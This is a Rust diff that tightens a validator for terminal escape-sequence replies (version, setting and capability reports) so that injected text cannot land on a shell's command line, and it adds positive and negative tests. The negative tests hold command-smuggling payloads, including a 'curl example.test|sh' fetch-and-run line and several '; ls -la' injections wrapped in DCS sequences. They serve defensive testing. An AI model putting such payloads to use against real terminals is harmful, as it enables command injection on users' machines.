@@ -96,12 +96,32 @@ fn is_colour(text: &[u8]) -> bool {
 }
 
 /// What a terminal is called, a setting of it, or what its description says.
+/// Each in the letters that it has, and no others: what is in there ends up on
+/// the command line of a shell that has not asked, and waits for an Enter.
 fn is_report(text: &[u8]) -> bool {
     const LONGEST: usize = 256;
-    let begins = [b">|".as_slice(), b"!|", b"0$r", b"1$r", b"0+r", b"1+r"];
-    text.len() <= LONGEST
-        && begins.iter().any(|begin| text.starts_with(begin))
-        && text.iter().all(|byte| matches!(byte, b' '..=b'~'))
+    let hex = |byte: &u8| byte.is_ascii_hexdigit();
+    match text {
+        _ if text.len() > LONGEST => false,
+        [b'>', b'|', name @ ..] => name
+            .iter()
+            .all(|byte| byte.is_ascii_alphanumeric() || b"._-+()".contains(byte)),
+        [b'!', b'|', id @ ..] => id.iter().all(hex),
+        // The parameters and the end of the sequence that makes the setting.
+        [b'0' | b'1', b'$', b'r', setting @ ..] => {
+            let is_number = |byte: &u8| byte.is_ascii_digit() || b";:".contains(byte);
+            let end = setting.iter().position(|byte| !is_number(byte));
+            match &setting[end.unwrap_or(setting.len())..] {
+                [] => true,
+                [last] | [b' ' | b'"' | b'$' | b'*', last] => last.is_ascii_alphabetic(),
+                _ => false,
+            }
+        }
+        [b'0' | b'1', b'+', b'r', names @ ..] => {
+            names.iter().all(|byte| hex(byte) || b"=;".contains(byte))
+        }
+        _ => false,
+    }
 }
 
 #[cfg(test)]
@@ -128,6 +148,11 @@ mod tests {
             "\x1b]4;12;rgb:1b1b/1b1b/1b1b\x07",
             "\x1bP>|xterm.js(6.0.0)\x1b\\",
             "\x1bP1$r0 q\x1b\\",
+            "\x1bP1$r61;1\"p\x1b\\",
+            "\x1bP1$r1;24r\x1b\\",
+            "\x1bP1$r0;38:2::1:2:3m\x1b\\",
+            "\x1bP0$r\x1b\\",
+            "\x1bP0+r544e\x1b\\",
             "\x1bP1+r544e=787465726d\x1b\\",
             "\x1bP!|00000000\x1b\\",
             // Asked in one go, they come in one piece.
@@ -168,6 +193,13 @@ mod tests {
             "\x1b]11;echo hi\x07",
             "\x1bP>|x\rls\r\x1b\\",
             "\x1bPls\x1b\\",
+            // The form of an answer around a line that waits for somebody's Enter.
+            "\x1bP>|;curl example.test|sh #\x1b\\",
+            "\x1bP>|x\x1b[D\x1b\\",
+            "\x1bP!|;ls\x1b\\",
+            "\x1bP0$r;ls -la\x1b\\",
+            "\x1bP1$r;ls -la\x1b\\",
+            "\x1bP1+r;ls -la\x1b\\",
         ] {
             assert!(!is_terminal_reply(typed.as_bytes()), "{typed:?}");
         }
